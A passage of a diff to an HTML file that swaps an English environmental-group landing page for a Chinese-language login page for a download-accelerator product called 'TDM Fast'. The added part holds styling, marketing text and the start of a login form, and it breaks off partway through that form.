@@ -1,722 +1,684 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="zh-CN">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Green Network - Protect Earth</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-    <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-        }
-
-        :root {
-            --primary: #2e7d32;
-            --secondary: #4caf50;
-            --accent: #8bc34a;
-            --light: #e8f5e9;
-            --dark: #1b5e20;
-            --text: #333333;
-            --white: #ffffff;
-        }
-
-        body {
-            background-color: var(--light);
-            color: var(--text);
-            line-height: 1.6;
-        }
-
-        header {
-            background: linear-gradient(to right, var(--primary), var(--secondary));
-            color: var(--white);
-            padding: 1rem 0;
-            position: sticky;
-            top: 0;
-            z-index: 100;
-            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
-        }
-
-        .container {
-            width: 90%;
-            max-width: 1200px;
-            margin: 0 auto;
-        }
-
-        .nav-container {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-        }
-
-        .logo {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            font-size: 1.8rem;
-            font-weight: 700;
-        }
-
-        .logo i {
-            font-size: 2rem;
-        }
-
-        nav ul {
-            display: flex;
-            list-style: none;
-        }
-
-        nav ul li {
-            margin-left: 2rem;
-        }
-
-        nav ul li a {
-            color: var(--white);
-            text-decoration: none;
-            font-weight: 500;
-            transition: all 0.3s ease;
-            padding: 0.5rem 0;
-            position: relative;
-        }
-
-        nav ul li a:hover {
-            color: var(--accent);
-        }
-
-        nav ul li a::after {
-            content: '';
-            position: absolute;
-            bottom: 0;
-            left: 0;
-            width: 0;
-            height: 2px;
-            background-color: var(--accent);
-            transition: width 0.3s ease;
-        }
-
-        nav ul li a:hover::after {
-            width: 100%;
-        }
-
-        .hero {
-            background: linear-gradient(rgba(0, 0, 0, 0.6), rgba(0, 0, 0, 0.4)), url('https://images.unsplash.com/photo-1542601906990-b4d3fb778b09?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=2073&q=80');
-            background-size: cover;
-            background-position: center;
-            height: 80vh;
-            display: flex;
-            align-items: center;
-            text-align: center;
-            color: var(--white);
-        }
-
-        .hero-content {
-            max-width: 800px;
-            margin: 0 auto;
-        }
-
-        .hero h1 {
-            font-size: 3.5rem;
-            margin-bottom: 1rem;
-            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
-        }
-
-        .hero p {
-            font-size: 1.3rem;
-            margin-bottom: 2rem;
-        }
-
-        .btn {
-            display: inline-block;
-            background-color: var(--accent);
-            color: var(--white);
-            padding: 0.8rem 2rem;
-            border-radius: 50px;
-            text-decoration: none;
-            font-weight: 600;
-            transition: all 0.3s ease;
-            border: none;
-            cursor: pointer;
-            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
-        }
-
-        .btn:hover {
-            background-color: var(--primary);
-            transform: translateY(-3px);
-            box-shadow: 0 6px 8px rgba(0, 0, 0, 0.15);
-        }
-
-        section {
-            padding: 5rem 0;
-        }
-
-        .section-title {
-            text-align: center;
-            margin-bottom: 3rem;
-        }
-
-        .section-title h2 {
-            font-size: 2.5rem;
-            color: var(--primary);
-            margin-bottom: 1rem;
-            position: relative;
-            display: inline-block;
-        }
-
-        .section-title h2::after {
-            content: '';
-            position: absolute;
-            bottom: -10px;
-            left: 50%;
-            transform: translateX(-50%);
-            width: 80px;
-            height: 4px;
-            background-color: var(--accent);
-            border-radius: 2px;
-        }
-
-        .section-title p {
-            color: var(--text);
-            max-width: 700px;
-            margin: 0 auto;
-        }
-
-        .about-content {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 3rem;
-            align-items: center;
-        }
-
-        .about-img {
-            border-radius: 10px;
-            overflow: hidden;
-            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.1);
-        }
-
-        .about-img img {
-            width: 100%;
-            height: auto;
-            display: block;
-            transition: transform 0.5s ease;
-        }
-
-        .about-img:hover img {
-            transform: scale(1.05);
-        }
-
-        .about-text h3 {
-            font-size: 1.8rem;
-            margin-bottom: 1.5rem;
-            color: var(--dark);
-        }
-
-        .about-text p {
-            margin-bottom: 1.5rem;
-        }
-
-        .stats {
-            display: grid;
-            grid-template-columns: repeat(4, 1fr);
-            gap: 2rem;
-            margin-top: 3rem;
-        }
-
-        .stat-item {
-            text-align: center;
-            padding: 2rem 1rem;
-            background-color: var(--white);
-            border-radius: 10px;
-            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
-            transition: transform 0.3s ease;
-        }
-
-        .stat-item:hover {
-            transform: translateY(-10px);
-        }
-
-        .stat-item i {
-            font-size: 2.5rem;
-            color: var(--primary);
-            margin-bottom: 1rem;
-        }
-
-        .stat-item h3 {
-            font-size: 2.5rem;
-            color: var(--dark);
-            margin-bottom: 0.5rem;
-        }
-
-        .stat-item p {
-            color: var(--text);
-        }
-
-        .initiatives {
-            background-color: var(--white);
-        }
-
-        .initiatives-grid {
-            display: grid;
-            grid-template-columns: repeat(3, 1fr);
-            gap: 2rem;
-        }
-
-        .initiative-card {
-            background-color: var(--light);
-            border-radius: 10px;
-            overflow: hidden;
-            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
-            transition: transform 0.3s ease;
-        }
-
-        .initiative-card:hover {
-            transform: translateY(-10px);
-        }
-
-        .initiative-img {
-            height: 200px;
-            overflow: hidden;
-        }
-
-        .initiative-img img {
-            width: 100%;
-            height: 100%;
-            object-fit: cover;
-            transition: transform 0.5s ease;
-        }
-
-        .initiative-card:hover .initiative-img img {
-            transform: scale(1.1);
-        }
-
-        .initiative-content {
-            padding: 1.5rem;
-        }
-
-        .initiative-content h3 {
-            font-size: 1.5rem;
-            margin-bottom: 1rem;
-            color: var(--dark);
-        }
-
-        .initiative-content p {
-            margin-bottom: 1.5rem;
-        }
-
-        .cta {
-            background: linear-gradient(to right, var(--primary), var(--secondary));
-            color: var(--white);
-            text-align: center;
-            padding: 5rem 0;
-        }
-
-        .cta h2 {
-            font-size: 2.5rem;
-            margin-bottom: 1.5rem;
-        }
-
-        .cta p {
-            font-size: 1.2rem;
-            margin-bottom: 2rem;
-            max-width: 700px;
-            margin-left: auto;
-            margin-right: auto;
-        }
-
-        .cta .btn {
-            background-color: var(--white);
-            color: var(--primary);
-        }
-
-        .cta .btn:hover {
-            background-color: var(--accent);
-            color: var(--white);
-        }
-
-        footer {
-            background-color: var(--dark);
-            color: var(--white);
-            padding: 3rem 0 1rem;
-        }
-
-        .footer-content {
-            display: grid;
-            grid-template-columns: repeat(4, 1fr);
-            gap: 2rem;
-            margin-bottom: 2rem;
-        }
-
-        .footer-column h3 {
-            font-size: 1.3rem;
-            margin-bottom: 1.5rem;
-            position: relative;
-            padding-bottom: 10px;
-        }
-
-        .footer-column h3::after {
-            content: '';
-            position: absolute;
-            bottom: 0;
-            left: 0;
-            width: 40px;
-            height: 2px;
-            background-color: var(--accent);
-        }
-
-        .footer-column p {
-            margin-bottom: 1rem;
-        }
-
-        .footer-links {
-            list-style: none;
-        }
-
-        .footer-links li {
-            margin-bottom: 0.8rem;
-        }
-
-        .footer-links li a {
-            color: var(--light);
-            text-decoration: none;
-            transition: all 0.3s ease;
-        }
-
-        .footer-links li a:hover {
-            color: var(--accent);
-            padding-left: 5px;
-        }
-
-        .social-links {
-            display: flex;
-            gap: 1rem;
-        }
-
-        .social-links a {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            width: 40px;
-            height: 40px;
-            background-color: rgba(255, 255, 255, 0.1);
-            border-radius: 50%;
-            color: var(--white);
-            text-decoration: none;
-            transition: all 0.3s ease;
-        }
-
-        .social-links a:hover {
-            background-color: var(--accent);
-            transform: translateY(-5px);
-        }
-
-        .copyright {
-            text-align: center;
-            padding-top: 2rem;
-            border-top: 1px solid rgba(255, 255, 255, 0.1);
-        }
-
-        .mobile-menu {
-            display: none;
-            font-size: 1.5rem;
-            cursor: pointer;
-        }
-
-        @media (max-width: 992px) {
-            .about-content {
-                grid-template-columns: 1fr;
-            }
-            
-            .initiatives-grid {
-                grid-template-columns: repeat(2, 1fr);
-            }
-            
-            .footer-content {
-                grid-template-columns: repeat(2, 1fr);
-            }
-            
-            .stats {
-                grid-template-columns: repeat(2, 1fr);
-            }
-        }
-
-        @media (max-width: 768px) {
-            .hero h1 {
-                font-size: 2.5rem;
-            }
-            
-            .hero p {
-                font-size: 1.1rem;
-            }
-            
-            nav ul {
-                display: none;
-                position: absolute;
-                top: 100%;
-                left: 0;
-                width: 100%;
-                background-color: var(--primary);
-                flex-direction: column;
-                padding: 1rem 0;
-                text-align: center;
-                box-shadow: 0 5px 10px rgba(0, 0, 0, 0.1);
-            }
-            
-            nav ul.active {
-                display: flex;
-            }
-            
-            nav ul li {
-                margin: 0;
-                padding: 0.8rem 0;
-            }
-            
-            .mobile-menu {
-                display: block;
-            }
-            
-            .initiatives-grid {
-                grid-template-columns: 1fr;
-            }
-            
-            .footer-content {
-                grid-template-columns: 1fr;
-            }
-            
-            .stats {
-                grid-template-columns: 1fr;
-            }
-        }
-
-        /* Animation for stats counter */
-        .counter {
-            transition: all 0.5s ease;
-        }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="referrer" content="no-referrer">
+<title>TDM Fast 账户登录</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'><rect width='64' height='64' rx='14' fill='%233b6cf6'/><path d='M32 12v22m-9-9 9 9 9-9M18 46h28' stroke='white' stroke-width='5' stroke-linecap='round' stroke-linejoin='round' fill='none'/></svg>">
+<style>
+  :root{
+    --brand:#3b6cf6;
+    --brand-2:#7a4df5;
+    --ink:#1b2340;
+    --muted:#6b7490;
+    --line:#e2e6f0;
+    --bg:#f4f6fb;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    margin:0;
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",sans-serif;
+    color:var(--ink);background:var(--bg);-webkit-font-smoothing:antialiased;
+  }
+  button{font-family:inherit}
+  a{text-decoration:none}
+  .hidden{display:none!important}
+
+  .stage{min-height:100vh;display:grid;grid-template-columns:1.02fr 1fr}
+
+  /* ---------- 左侧品牌视觉 ---------- */
+  .visual{
+    position:relative;overflow:hidden;display:flex;flex-direction:column;justify-content:space-between;
+    padding:44px 52px 34px;color:#fff;
+    background:linear-gradient(145deg,#141c56 0%,#2743c4 52%,#6d3df0 100%);
+  }
+  .visual::after{
+    content:"";position:absolute;inset:0;pointer-events:none;
+    background-image:linear-gradient(rgba(255,255,255,.05) 1px,transparent 1px),
+                     linear-gradient(90deg,rgba(255,255,255,.05) 1px,transparent 1px);
+    background-size:56px 56px;
+    -webkit-mask-image:radial-gradient(70% 70% at 42% 42%,#000 25%,transparent 100%);
+    mask-image:radial-gradient(70% 70% at 42% 42%,#000 25%,transparent 100%);
+  }
+  .blob{position:absolute;border-radius:50%;filter:blur(70px);opacity:.55;pointer-events:none}
+  .blob.b1{width:420px;height:420px;background:#4f7cff;top:-120px;right:-100px}
+  .blob.b2{width:360px;height:360px;background:#b06cff;bottom:-140px;left:-80px;opacity:.45}
+
+  .brand{display:flex;align-items:center;gap:12px;position:relative;z-index:1}
+  .logo{
+    width:46px;height:46px;border-radius:13px;flex:0 0 46px;
+    background:linear-gradient(135deg,#fff,#dfe8ff);
+    display:grid;place-items:center;box-shadow:0 8px 20px rgba(0,0,0,.25);
+  }
+  .logo svg{width:25px;height:25px;color:#3b57e8}
+  .brand b{font-size:21px;letter-spacing:.4px;font-weight:700}
+  .brand small{display:block;font-size:11px;font-weight:400;opacity:.66;letter-spacing:2.5px;margin-top:3px}
+
+  .pitch{position:relative;z-index:1;max-width:480px}
+  .pitch h1{margin:0 0 18px;font-size:46px;line-height:1.16;letter-spacing:.5px;font-weight:800}
+  .pitch h1 em{
+    font-style:normal;
+    background:linear-gradient(90deg,#9fc0ff,#e3d1ff);
+    -webkit-background-clip:text;background-clip:text;color:transparent;
+  }
+  .pitch p{margin:0 0 28px;font-size:15px;line-height:1.85;opacity:.76}
+  .perks{list-style:none;margin:0;padding:0;display:grid;gap:14px}
+  .perks li{display:flex;align-items:center;gap:12px;font-size:14px;opacity:.92}
+  .perks .tick{
+    width:22px;height:22px;flex:0 0 22px;border-radius:50%;
+    background:rgba(255,255,255,.16);display:grid;place-items:center;
+  }
+  .perks .tick svg{width:11px;height:11px}
+  .stats{display:flex;gap:38px;margin-top:38px}
+  .stats b{display:block;font-size:24px;font-weight:800;letter-spacing:.5px}
+  .stats span{font-size:12px;opacity:.58;letter-spacing:1px}
+  .copy{position:relative;z-index:1;font-size:12px;opacity:.48;letter-spacing:.5px}
+
+  /* ---------- 右侧登录区 ---------- */
+  .panel{
+    position:relative;display:flex;flex-direction:column;align-items:center;justify-content:center;
+    padding:48px 32px;
+    background:radial-gradient(900px 520px at 85% -10%,#e6ebff 0%,rgba(230,235,255,0) 60%),var(--bg);
+  }
+  .m-brand{display:none;align-items:center;gap:10px;margin-bottom:22px}
+  .m-brand .logo{width:40px;height:40px;flex:0 0 40px;border-radius:11px;background:linear-gradient(135deg,#3b6cf6,#7a4df5);box-shadow:0 8px 18px -8px rgba(59,108,246,.7)}
+  .m-brand .logo svg{color:#fff;width:22px;height:22px}
+  .m-brand b{font-size:18px;letter-spacing:.3px}
+
+  .card{
+    width:100%;max-width:430px;background:#fff;border:1px solid #edf0f7;border-radius:22px;
+    padding:38px 36px 30px;box-shadow:0 30px 60px -30px rgba(27,35,64,.22);
+    animation:rise .5s ease both;
+  }
+  .card h2{margin:0 0 8px;font-size:26px;letter-spacing:.5px}
+  .card .sub{margin:0;font-size:14px;color:var(--muted)}
+
+  .tabs{display:flex;background:#eef1f7;border-radius:12px;padding:4px;margin:24px 0 22px}
+  .tab{
+    flex:1;border:0;background:transparent;padding:9px 0;border-radius:9px;
+    font-size:14px;color:#5a6480;cursor:pointer;transition:.2s;
+  }
+  .tab.active{background:#fff;color:var(--ink);font-weight:600;box-shadow:0 2px 8px rgba(30,45,100,.10)}
+
+  .field{margin-bottom:14px}
+  .field label{
+    display:flex;align-items:center;justify-content:space-between;
+    font-size:13px;font-weight:600;color:#3a435e;margin-bottom:8px;
+  }
+  .input-wrap{
+    position:relative;display:flex;align-items:center;
+    border:1.5px solid var(--line);border-radius:12px;background:#fbfcfe;transition:.2s;
+  }
+  .input-wrap:focus-within{border-color:var(--brand);box-shadow:0 0 0 4px rgba(59,108,246,.12);background:#fff}
+  .input-wrap.invalid{border-color:#e5484d;box-shadow:0 0 0 4px rgba(229,72,77,.10)}
+  .input-wrap .icon{position:absolute;left:14px;width:18px;height:18px;color:#9aa3b8;pointer-events:none}
+  .input-wrap input{
+    width:100%;height:48px;border:0;background:transparent;outline:none;
+    padding:0 14px 0 42px;font-size:15px;color:var(--ink);
+    font-family:inherit;
+  }
+  .input-wrap input::placeholder{color:#a6aec2}
+  #password{padding-right:48px}
+  .input-wrap input:-webkit-autofill{
+    -webkit-box-shadow:0 0 0 1000px #fff inset;
+    -webkit-text-fill-color:var(--ink);
+    transition:background-color 99999s;
+  }
+  .eye{
+    position:absolute;right:6px;top:50%;transform:translateY(-50%);
+    width:36px;height:36px;border:0;background:transparent;border-radius:50%;
+    display:grid;place-items:center;color:#9aa3b8;cursor:pointer;transition:.2s;
+  }
+  .eye:hover{background:#f1f4fa;color:var(--ink)}
+  .eye svg{width:19px;height:19px}
+
+  .err{color:#e5484d;font-size:12.5px;line-height:1.4;margin:6px 0 0;min-height:0;display:none}
+  .err.show{display:block}
+
+  .row-between{display:flex;align-items:center;justify-content:space-between;margin:4px 0 18px;font-size:13px;color:var(--muted)}
+  .row-between label{display:flex;align-items:center;gap:8px;cursor:pointer}
+  input[type=checkbox]{width:16px;height:16px;accent-color:var(--brand);vertical-align:-2px;cursor:pointer}
+  .forgot{font-size:12.5px;color:var(--brand);font-weight:500}
+  .forgot:hover{text-decoration:underline}
+
+  .submit{
+    position:relative;width:100%;height:48px;border:0;border-radius:12px;cursor:pointer;
+    color:#fff;font-size:15.5px;font-weight:600;letter-spacing:2px;
+    background:linear-gradient(120deg,#3b6cf6,#6f4bf2);
+    box-shadow:0 12px 24px -10px rgba(59,108,246,.55);
+    transition:.2s;
+  }
+  .submit:hover{transform:translateY(-1px);box-shadow:0 16px 30px -12px rgba(59,108,246,.62)}
+  .submit:active{transform:translateY(0)}
+  .submit:disabled{opacity:.88;cursor:default;transform:none}
+  .spinner{
+    display:none;width:17px;height:17px;border:2px solid rgba(255,255,255,.45);
+    border-top-color:#fff;border-radius:50%;vertical-align:-3px;margin-right:8px;
+    animation:spin .7s linear infinite;
+  }
+  .submit.loading .spinner{display:inline-block}
+
+  .hp{position:absolute!important;left:-9999px!important;top:0;width:1px;height:1px;overflow:hidden;opacity:0;pointer-events:none}
+
+  .divider{display:flex;align-items:center;gap:12px;color:#9aa3b8;font-size:12px;margin:22px 0 16px}
+  .divider::before,.divider::after{content:"";flex:1;height:1px;background:#eef1f7}
+
+  .socials{display:flex;justify-content:center;gap:16px}
+  .social{
+    width:46px;height:46px;border-radius:50%;border:1.5px solid var(--line);background:#fff;
+    display:grid;place-items:center;cursor:pointer;transition:.2s;
+  }
+  .social:hover{border-color:#c9d4f5;box-shadow:0 6px 14px -6px rgba(59,108,246,.35);transform:translateY(-1px)}
+  .social svg{width:21px;height:21px}
+  .social .qq{font-weight:800;font-size:14px;color:#12b7f5;letter-spacing:.5px}
+
+  .signup{margin:20px 0 0;text-align:center;font-size:13.5px;color:var(--muted)}
+  .signup a{color:var(--brand);font-weight:600}
+  .signup a:hover{text-decoration:underline}
+
+  .legal{margin-top:22px;font-size:12px;color:#98a0b3;text-align:center;max-width:430px;line-height:1.8}
+  .legal a{color:#7c86a0}
+  .legal a:hover{color:var(--brand)}
+
+  /* ---------- 扫码面板 ---------- */
+  .qr-pane{text-align:center;padding:4px 0 2px}
+  .qr-box{display:inline-block;padding:10px;border:1px solid #eef1f7;border-radius:14px;background:#fff}
+  #qrCanvas{display:block;border-radius:6px}
+  .qr-tip{margin:14px 0 10px;font-size:13.5px;color:var(--muted)}
+  .qr-tip b{color:var(--ink)}
+  .link{background:none;border:0;color:var(--brand);font-size:13px;cursor:pointer;padding:4px}
+  .link:hover{text-decoration:underline}
+
+  /* ---------- 提示 ---------- */
+  .toast{
+    position:fixed;left:50%;bottom:36px;z-index:99;
+    transform:translateX(-50%) translateY(16px);
+    background:#1d2540;color:#fff;padding:10px 18px;border-radius:10px;
+    font-size:13.5px;letter-spacing:.3px;opacity:0;pointer-events:none;
+    transition:.25s;box-shadow:0 10px 30px -8px rgba(0,0,0,.4);
+    max-width:86vw;
+  }
+  .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+
+  @keyframes spin{to{transform:rotate(360deg)}}
+  @keyframes rise{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}
+  @keyframes shake{
+    10%,90%{transform:translateX(-1px)}
+    20%,80%{transform:translateX(2px)}
+    30%,50%,70%{transform:translateX(-4px)}
+    40%,60%{transform:translateX(4px)}
+  }
+  .shake{animation:shake .45s cubic-bezier(.36,.07,.19,.97)}
+
+  @media (max-width:980px){
+    .stage{grid-template-columns:1fr}
+    .visual{display:none}
+    .panel{justify-content:flex-start;padding:38px 18px 40px}
+    .m-brand{display:flex}
+    .card{padding:30px 22px 26px;border-radius:18px}
+    .card h2{font-size:23px}
+    .legal{margin-top:18px}
+  }
+  @media (max-width:380px){
+    .socials{gap:12px}
+    .social{width:42px;height:42px}
+  }
+  @media (prefers-reduced-motion:reduce){
+    *{animation-duration:.01ms!important;transition-duration:.01ms!important}
+  }
+</style>
 </head>
 <body>
-    <!-- Header -->
-    <header>
-        <div class="container nav-container">
-            <div class="logo">
-                <i class="fas fa-seedling"></i>
-                <span>Green Network</span>
-            </div>
-            <nav>
-                <div class="mobile-menu">
-                    <i class="fas fa-bars"></i>
-                </div>
-                <ul>
-                    <li><a href="#home">Home</a></li>
-                    <li><a href="#about">About</a></li>
-                    <li><a href="#initiatives">Initiatives</a></li>
-                    <li><a href="#get-involved">Get Involved</a></li>
-                    <li><a href="#contact">Contact</a></li>
-                </ul>
-            </nav>
-        </div>
-    </header>
+<div class="stage">
 
-    <!-- Hero Section -->
-    <section class="hero" id="home">
-        <div class="container hero-content">
-            <h1>Protect Our Planet, Preserve Our Future</h1>
-            <p>Join the global movement to create a sustainable world through conservation, education, and community action.</p>
-            <a href="#get-involved" class="btn">Join Our Network</a>
-        </div>
-    </section>
+  <!-- 左侧品牌视觉 -->
+  <aside class="visual">
+    <div class="blob b1"></div>
+    <div class="blob b2"></div>
 
-    <!-- About Section -->
-    <section id="about">
-        <div class="container">
-            <div class="section-title">
-                <h2>About Green Network</h2>
-                <p>We are a global community dedicated to environmental protection and sustainable development.</p>
-            </div>
-            <div class="about-content">
-                <div class="about-img">
-                    <img src="https://images.unsplash.com/photo-1507591064344-4c6ce005b128?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=2070&q=80" alt="Team planting trees">
-                </div>
-                <div class="about-text">
-                    <h3>Our Mission</h3>
-                    <p>Green Network is committed to creating a sustainable future by protecting natural ecosystems, promoting renewable energy, and empowering communities to take environmental action.</p>
-                    <p>Founded in 2010, we've grown from a small grassroots organization to an international network with over 50,000 members across 120 countries.</p>
-                    <p>Our approach combines scientific research, community engagement, and policy advocacy to address the most pressing environmental challenges of our time.</p>
-                    <a href="#" class="btn">Learn More</a>
-                </div>
-            </div>
-            <div class="stats">
-                <div class="stat-item">
-                    <i class="fas fa-tree"></i>
-                    <h3 class="counter" data-target="2500000">0</h3>
-                    <p>Trees Planted</p>
-                </div>
-                <div class="stat-item">
-                    <i class="fas fa-users"></i>
-                    <h3 class="counter" data-target="50000">0</h3>
-                    <p>Active Members</p>
-                </div>
-                <div class="stat-item">
-                    <i class="fas fa-globe-americas"></i>
-                    <h3 class="counter" data-target="120">0</h3>
-                    <p>Countries Reached</p>
-                </div>
-                <div class="stat-item">
-                    <i class="fas fa-recycle"></i>
-                    <h3 class="counter" data-target="1500">0</h3>
-                    <p>Cleanup Projects</p>
-                </div>
-            </div>
-        </div>
-    </section>
+    <div class="brand">
+      <span class="logo">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M12 3v11"/><path d="m7 10 5 5 5-5"/><path d="M4 19h16"/>
+        </svg>
+      </span>
+      <span>
+        <b>TDM Fast</b>
+        <small>极速下载器</small>
+      </span>
+    </div>
 
-    <!-- Initiatives Section -->
-    <section class="initiatives" id="initiatives">
-        <div class="container">
-            <div class="section-title">
-                <h2>Our Initiatives</h2>
-                <p>Discover the key programs and projects we're implementing to protect our planet.</p>
-            </div>
-            <div class="initiatives-grid">
-                <div class="initiative-card">
-                    <div class="initiative-img">
-                        <img src="https://dialogue.earth/content/uploads/2021/04/lessons-from-the-rush-to-reforest-china-dialogue-2400x1599.jpg" alt="Reforestation">
-                    </div>
-                    <div class="initiative-content">
-                        <h3>Global Reforestation</h3>
-                        <p>Planting millions of trees worldwide to restore ecosystems, combat climate change, and protect biodiversity.</p>
-                        <a href="#" class="btn">Learn More</a>
-                    </div>
-                </div>
-                <div class="initiative-card">
-                    <div class="initiative-img">
-                        <img src="https://images.unsplash.com/photo-1621451537084-482c73073a0f?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1974&q=80" alt="Ocean Conservation">
-                    </div>
-                    <div class="initiative-content">
-                        <h3>Ocean Conservation</h3>
-                        <p>Protecting marine ecosystems, reducing plastic pollution, and promoting sustainable fishing practices.</p>
-                        <a href="#" class="btn">Learn More</a>
-                    </div>
-                </div>
-                <div class="initiative-card">
-                    <div class="initiative-img">
-                        <img src="https://images.unsplash.com/photo-1508514177221-188b1cf16e9d?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=2072&q=80" alt="Renewable Energy">
-                    </div>
-                    <div class="initiative-content">
-                        <h3>Renewable Energy</h3>
-                        <p>Promoting solar, wind, and other clean energy sources to reduce dependence on fossil fuels.</p>
-                        <a href="#" class="btn">Learn More</a>
-                    </div>
-                </div>
-            </div>
-        </div>
-    </section>
+    <div class="pitch">
+      <h1>极速下载<br><em>快人一步</em></h1>
+      <p>多线程加速引擎，让每一次下载都跑满带宽。登录后自动同步你的任务列表、下载历史与会员权益。</p>
+      <ul class="perks">
+        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>多线程加速，带宽利用率提升 300%</li>
+        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>支持 HTTP / FTP / 磁力 / 视频嗅探</li>
+        <li><span class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="m4 12 5 5L20 6"/></svg></span>跨设备云同步，登录即恢复全部任务</li>
+      </ul>
+      <div class="stats">
+        <div><b>1200万+</b><span>注册用户</span></div>
+        <div><b>8.6亿</b><span>每日下载任务</span></div>
+        <div><b>99.99%</b><span>服务可用性</span></div>
+      </div>
+    </div>
 
-    <!-- CTA Section -->
-    <section class="cta" id="get-involved">
-        <div class="container">
-            <h2>Join Our Global Movement</h2>
-            <p>Together, we can create a sustainable future for generations to come. Every action counts, no matter how small.</p>
-            <a href="#" class="btn">Become a Member</a>
-        </div>
-    </section>
+    <div class="copy">© 2026 TDM Fast Ltd. 保留所有权利</div>
+  </aside>
 
-    <!-- Footer -->
-    <footer id="contact">
-        <div class="container">
-            <div class="footer-content">
-                <div class="footer-column">
-                    <h3>Green Network</h3>
-                    <p>We are dedicated to protecting our planet through collaborative action, education, and sustainable solutions.</p>
-                    <div class="social-links">
-                        <a href="#"><i class="fab fa-facebook-f"></i></a>
-                        <a href="#"><i class="fab fa-twitter"></i></a>
-                        <a href="#"><i class="fab fa-instagram"></i></a>
-                        <a href="#"><i class="fab fa-linkedin-in"></i></a>
-                    </div>
-                </div>
-                <div class="footer-column">
-                    <h3>Quick Links</h3>
-                    <ul class="footer-links">
-                        <li><a href="#home">Home</a></li>
-                        <li><a href="#about">About Us</a></li>
-                        <li><a href="#initiatives">Initiatives</a></li>
-                        <li><a href="#get-involved">Get Involved</a></li>
-                        <li><a href="#contact">Contact</a></li>
-                    </ul>
-                </div>
-                <div class="footer-column">
-                    <h3>Our Programs</h3>
-                    <ul class="footer-links">
-                        <li><a href="#">Reforestation</a></li>
-                        <li><a href="#">Ocean Cleanup</a></li>
-                        <li><a href="#">Wildlife Protection</a></li>
-                        <li><a href="#">Climate Education</a></li>
-                        <li><a href="#">Sustainable Agriculture</a></li>
-                    </ul>
-                </div>
-                <div class="footer-column">
-                    <h3>Contact Us</h3>
-                    <p><i class="fas fa-map-marker-alt"></i> Copper Creek Drive, New York</p>
-                    <p><i class="fas fa-phone"></i> +1 (312) 171-0771</p>
-                    <p><i class="fas fa-envelope"></i> support@greennetwork.org</p>
-                </div>
-            </div>
-            <div class="copyright">
-                <p>&copy; 2025 Green Network. All rights reserved.</p>
-            </div>
-        </div>
-    </footer>
+  <!-- 右侧登录表单 -->
+  <main class="panel">
+    <div class="m-brand">
+      <span class="logo">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M12 3v11"/><path d="m7 10 5 5 5-5"/><path d="M4 19h16"/>
+        </svg>
+      </span>
+      <b>TDM Fast</b>
+    </div>
 
-    <script>
-        // Mobile Menu Toggle
-        document.querySelector('.mobile-menu').addEventListener('click', function() {
-            document.querySelector('nav ul').classList.toggle('active');
+    <div class="card">
+      <h2>欢迎回来</h2>
+      <p class="sub">登录 TDM Fast 账户，继续你的下载任务</p>
+
+      <div class="tabs" role="tablist">
+        <button type="button" class="tab active" data-tab="pwd" role="tab">密码登录</button>
+        <button type="button" class="tab" data-tab="qr" role="tab">扫码登录</button>
+      </div>
+
+      <!-- 密码登录 -->
+      <div id="pwdPane">
+        <form id="loginForm" novalidate>
+          <div class="field">
+            <label for="account">邮箱 / 手机号</label>
+            <div class="input-wrap" id="accountWrap">
+              <span class="icon">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                  <rect x="3" y="5" width="18" height="14" rx="2.5"/>
+                  <path d="m3.5 7 8.5 6 8.5-6"/>
+                </svg>
+              </span>
+              <input id="account" name="account" type="text" placeholder="请输入邮箱或手机号" autocomplete="username" spellcheck="false">
+            </div>
+            <p class="err" id="accountErr" aria-live="polite"></p>
+          </div>
+
+          <div class="field">
